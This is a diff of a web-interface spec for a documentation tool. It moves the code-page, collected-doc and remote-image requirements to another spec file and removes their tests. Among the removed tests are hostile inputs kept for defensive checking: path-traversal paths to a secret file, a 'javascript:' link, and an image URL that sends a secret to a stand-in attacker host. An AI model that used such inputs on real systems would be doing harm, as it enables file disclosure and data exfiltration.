@@ -46,32 +46,19 @@ over browses its domains, features and use cases rather than reading the Markdow
 - **WEB-24** (deterministic) A page with a diagram must load the `mermaid` script from `/assets/` to draw it and keep
   the source of the diagram in the page; a page without a diagram must not load it.
 - **WEB-25** (deterministic) withdrawn: moved to WIT-16 (`specs/web-items.md`).
-- **WEB-26** (deterministic) The page of a file the docs cite, `/code/<path>`, must show its lines numbered, within the
-  window `read_source` serves: from the first line, 200 lines by default and 400 at most, a line longer than 400
-  characters cut.
-- **WEB-27** (deterministic) With `?lines=<start>-<end>` (or `?lines=<start>`), the page of a file must show its lines
-  from 10 before `start` to 10 after `end`, within the window of WEB-26, and mark the lines `start` to `end` as cited.
-- **WEB-28** (deterministic) The page of a file must list the last 10 commits that changed it, each with its short
-  hash, its date and its subject, without its author.
-- **WEB-29** (deterministic) The page of a file must list the features, the use cases and the business rules that cite
-  it, each a link to its page (a rule to the page of its feature).
-- **WEB-30** (deterministic) The page of a file must be flagged as stale when the file was modified or deleted since
-  the run.
-- **WEB-31** (deterministic) The status 404 and the not-found page must answer a `/code/` path that is not a plain
-  path inside the repository, or that no feature, step or rule cites and no item of the debt page lists (DBT-21).
-- **WEB-32** (deterministic) The page of a cited file must say why and show none of its lines when `read_source`
-  refuses to show it (a symbolic link on its way, deleted, binary, larger than 1 MB, a range past its end).
-- **WEB-33** (deterministic) Each cited line of a step, source file of a feature and code evidence of a rule must be a
-  link to the page of its file, at its lines when it has some.
-- **WEB-34** (deterministic) The files page, `/files`, must show the tree of the source files of the last run (those
-  whose hash it recorded, those the docs cite and those the debt page lists), each directory with the number of its
-  files cited out of its files, each file with the number of features, use cases and rules that cite it.
-- **WEB-35** (deterministic) On the files page, a cited file must be a link to its page.
-- **WEB-36** (deterministic) On the files page, a file no doc cites must be flagged `not cited`, with a link to its
-  page only when an item of the debt page lists it (DBT-21).
+- **WEB-26** (deterministic) withdrawn: moved to WCD-3 (`specs/web-code.md`).
+- **WEB-27** (deterministic) withdrawn: moved to WCD-4 (`specs/web-code.md`).
+- **WEB-28** (deterministic) withdrawn: moved to WCD-5 (`specs/web-code.md`).
+- **WEB-29** (deterministic) withdrawn: moved to WCD-6 (`specs/web-code.md`).
+- **WEB-30** (deterministic) withdrawn: moved to WCD-9 (`specs/web-code.md`).
+- **WEB-31** (deterministic) withdrawn: moved to WCD-10 (`specs/web-code.md`).
+- **WEB-32** (deterministic) withdrawn: moved to WCD-11 (`specs/web-code.md`).
+- **WEB-33** (deterministic) withdrawn: moved to WCD-7 (`specs/web-code.md`).
+- **WEB-34** (deterministic) withdrawn: moved to WCD-1 (`specs/web-code.md`).
+- **WEB-35** (deterministic) withdrawn: moved to WCD-2 (`specs/web-code.md`).
+- **WEB-36** (deterministic) withdrawn: moved to WCD-12 (`specs/web-code.md`).
 - **WEB-37** (deterministic) Every page must link to the files page.
-- **WEB-38** (deterministic) The page of a file whose window ends before its last line must link to the page showing
-  the next lines, `?from=<line>`, which shows the window from that line with no line marked.
+- **WEB-38** (deterministic) withdrawn: moved to WCD-13 (`specs/web-code.md`).
 - **WEB-39** (deterministic) Every page must show a search box that sends its query to `/search?q=<query>` on
   submit, and as an `htmx` request while it is typed, 300 ms after the last change, the answer to a request still
   running replaced by that of the last one.
@@ -93,18 +80,14 @@ over browses its domains, features and use cases rather than reading the Markdow
 - **WEB-46** (deterministic) Each concept of the glossary page must list the use cases that use it, each a link to
   its page: a use case uses a concept when one of its steps cites a file the
   concept was read from, or when a business rule that applies to the use case names the concept.
-- **WEB-47** (deterministic) The page of a collected doc, `/docs/<path>`, must show the Markdown doc of the
-  repository at that path, among those `retrodoc generate` reads, rendered as HTML.
-- **WEB-48** (deterministic) Each heading of a collected doc page must carry the anchor `anchor` gives its text, the
-  one the links of WIT-15 point to.
-- **WEB-49** (deterministic) The raw HTML of a collected doc must be shown as text, not as markup.
-- **WEB-50** (deterministic) A link or an image of a collected doc must be shown as its text alone when its URL has a
-  scheme other than `http`, `https` or `mailto`.
-- **WEB-51** (deterministic) The status 404 and the not-found page must answer a `/docs/` path that is not one of the
-  collected docs.
+- **WEB-47** (deterministic) withdrawn: moved to WCD-8 (`specs/web-code.md`).
+- **WEB-48** (deterministic) withdrawn: moved to WCD-15 (`specs/web-code.md`).
+- **WEB-49** (deterministic) withdrawn: moved to WCD-16 (`specs/web-code.md`).
+- **WEB-50** (deterministic) withdrawn: moved to WCD-17 (`specs/web-code.md`).
+- **WEB-51** (deterministic) withdrawn: moved to WCD-18 (`specs/web-code.md`).
 - **WEB-52** (deterministic) Every page must link to the rules page and to the actors page.
 - **WEB-53** (deterministic) The rules page, `/rules`, must list every business rule of the last run, in the order of
-  the run, each with its statement, its kind, its confidence, its evidence as on the page of its feature (WEB-33), and
+  the run, each with its statement, its kind, its confidence, its evidence as on the page of its feature (WCD-7), and
   a link to its item on the page of its feature (`#rule-<slug>`) labelled with the feature and its domain.
 - **WEB-54** (deterministic) The rules page must keep only the rules of the kind `?kind=<kind>` (`validation`,
   `permission`, `state_transition`, `limit`, `computation`), of the domain `?domain=<slug>` and of the feature
@@ -118,8 +101,7 @@ over browses its domains, features and use cases rather than reading the Markdow
 - **WEB-58** (deterministic) withdrawn: moved to WAC-3, the matrix dropped (WAC-8).
 - **WEB-59** (deterministic) withdrawn: moved to WAC-3.
 - **WEB-60** (deterministic) withdrawn: moved to WAC-4.
-- **WEB-61** (deterministic) On the page of a cited file, a rule that cites it must link to its item on the page of
-  its feature (`#rule-<slug>`).
+- **WEB-61** (deterministic) withdrawn: moved to WCD-14 (`specs/web-code.md`).
 - **WEB-62** (deterministic) The name of the application must be the `name` of the `[project]` section of
   `retrodoc.toml` when it is set and not blank, else the name of the directory of the repository.
 - **WEB-63** (deterministic) Every page must show the name of the application in its header and end its title with
@@ -223,12 +205,7 @@ over browses its domains, features and use cases rather than reading the Markdow
 - **WEB-125** (deterministic) The features of the domain that gathers what no domain claimed (`uncategorized`),
   their use cases and their business rules must be shown on no page of the last run and linked from none, as the
   Markdown docs leave them out (EDM): no page links to `/domains/uncategorized` nor to an item under it.
-- **WEB-126** (deterministic) A remote image of a collected doc, of a narrative (WIT-8) or of an answer or a proposal
-  of the ask page (`specs/web-ask.md`) must be shown as its alt text (its URL when the alt text is blank), as the text of a link
-  to its URL, or alone inside a link, and never as an `<img>`. An image is
-  remote when its URL has the scheme `http` or `https`, or opens on two characters each `/` or `\` (a URL of the
-  scheme of the page), the blanks and control characters ignored as WEB-50 ignores them; any other image of a safe
-  URL stays an `<img>`.
+- **WEB-126** (deterministic) withdrawn: moved to WCD-19 (`specs/web-code.md`).
 - **WEB-127** (deterministic) Every response of the server must carry the header `Content-Security-Policy` with the
   value `default-src 'self'; img-src 'self' data:; style-src 'self' 'unsafe-inline'; object-src 'none'; base-uri
   'none'; form-action 'self'`: the browser loads the scripts, the styles, the images, the fonts and the connections of
@@ -248,23 +225,6 @@ over browses its domains, features and use cases rather than reading the Markdow
 - (WEB-78) Given `language = "Français"` or `"fr-FR"`, then the pages carry `lang="fr"`.
 - (WEB-24) Given a client whose `Accept-Encoding` does not name gzip, then the script, stored compressed, is refused
   with the status 406.
-- (WEB-27) Given `?lines=` that is not a line or a range of lines, then the page shows the file from its first line,
-  with no line marked.
-- (WEB-27) Given `?lines=1-3`, then the window starts at line 1.
-- (WEB-32) Given `?lines=` whose start is past the end of a file whose last lines are within the 10 lines before it,
-  then the page says the range is past the end rather than showing those last lines.
-- (WEB-32) Given an empty cited file, then the page says it is empty; with `?lines=`, that the range is past the end.
-- (WEB-38) Given cited lines wider than the window, then the link to the next lines follows the last line shown.
-- (WEB-28) Given a repository with no git history, then the page says the history is not available and still shows
-  the lines.
-- (WEB-30) Given a file with no recorded hash, then the page is not flagged.
-- (WEB-31) Given `/code/../secret.txt`, `/code/%2E%2E/secret.txt` or a file of the repository no doc cites and the
-  debt does not list, then the answer is 404 and holds none of its content.
-- (WEB-32) Given a cited symbolic link to a file outside the repository, then the page says links are not followed
-  and holds none of the target's content.
-- (WEB-33) Given a cited reference with no line, then it links to the page of its file with no `lines`.
-- (WEB-34) Given a cited file whose hash the run did not record (left out by the file budget), then it is in the tree.
-- (WEB-34) Given a directory of two files of which one is cited, then it shows `1/2` cited.
 
 - (WEB-40) Given an empty query, then the search page shows the box and no result, nor the not-documented answer.
 - (WEB-40) Given more than 10 hits, then the 10 best are shown: the same as `retrodoc search` with its default limit.
@@ -273,16 +233,12 @@ over browses its domains, features and use cases rather than reading the Markdow
 - (WEB-10, WEB-42) Given a query `<script>`, then the words it names are shown as text.
 - (WEB-45) Given a repository with no glossary saved, then the page says no concept was found.
 - (WEB-46) Given a concept no use case uses, then it is listed with no use case.
-- (WEB-47) Given a repository with no run yet, then its collected docs are still served.
-- (WEB-47) Given a doc that opens on a YAML front matter, then the page shows the doc without it.
 - (WEB-43) Given a repository with no run yet, then an `htmx` search gets a fragment that says to run `generate`.
 - (WEB-43) Given the query `a`, then an `htmx` search gets an empty answer, and a submit the search page.
 - (WEB-43, WEB-109) Given a box emptied, then the `htmx` search gets an empty answer and the panel closes.
 - (WEB-109) Given more than 10 hits, then the panel shows the 10 of the search page and its link to the full page.
 - (WEB-112) Given the last option active, when Down is pressed, then the first is active.
 - (WEB-111) Given the focus in the question field of the ask page, when `/` is pressed, then it is typed there.
-- (WEB-48) Given two headings with the same text, then both carry the same anchor, as the links of WIT-15 do.
-- (WEB-50) Given `[x](javascript:alert(1))`, then the page shows `x` with no link; a relative link is kept.
 - (WEB-53) Given a rule whose feature is not in the run (artifacts of an older run), then it is listed without a link,
   and no `?domain=` keeps it.
 - (WEB-53) Given a run with no business rule, then the page says none was found rather than that none matches.
@@ -301,14 +257,6 @@ over browses its domains, features and use cases rather than reading the Markdow
   rules, actors, glossary, debt, files and code pages nor the search list them, and a crawl of every page from the
   home page meets no 404; `/domains/uncategorized` answers 404 (WIT-16).
 
-- (WEB-126) Given `![build](https://ci.example/badge.svg)` in a collected doc, then the page shows a link `build` to
-  that URL and no `<img>`; given `![](https://ci.example/badge.svg)`, then the text of the link is the URL.
-- (WEB-126) Given `[![build](https://ci.example/badge.svg)](https://ci.example/job)`, then the page shows one link
-  `build` to the job, no link nested in it.
-- (WEB-126) Given `![logo](//cdn.example/logo.png)` or `![logo](/\cdn.example/logo.png)`, then it is a remote image;
-  given `![diagram](img/flow.png)`, then it stays an `<img>`.
-- (WEB-126) Given an answer of the ask page holding `![x](https://evil.example/?q=secret)`, then the answer shows a link,
-  which the browser does not follow until the reader clicks it.
 - (WEB-127) Given a page, an asset, the not-found page or a refused request, then its response carries the policy.
 - (WEB-127) Given a template, then it holds no `hx-on` attribute: `htmx` compiles its handler with `new Function`,
   which the policy blocks; the handlers of the ask page are listeners of `assets/ask.js`.
@@ -319,9 +267,6 @@ over browses its domains, features and use cases rather than reading the Markdow
   `retrodoc search` (`specs/docs-search.md`); a word is matched once typed whole.
 - The delay of the search as it is typed is not adapted to the size of the run.
 - The glossary shows no attributes nor associations of a concept, and has no page per concept.
-- The files and images a collected doc links to are not served: only the collected Markdown docs are.
-- No line of a file the docs don't cite is ever served: the files page shows only the path of such a file (ADR 0016).
-- No syntax highlighting: the code is plain text with line numbers.
 - The diagram is drawn by the browser: whether `mermaid` succeeds on an LLM-written diagram is not required, only that
   its source stays in the page.
 - The rules page has no free-text filter: the search covers the rules (WEB-40).
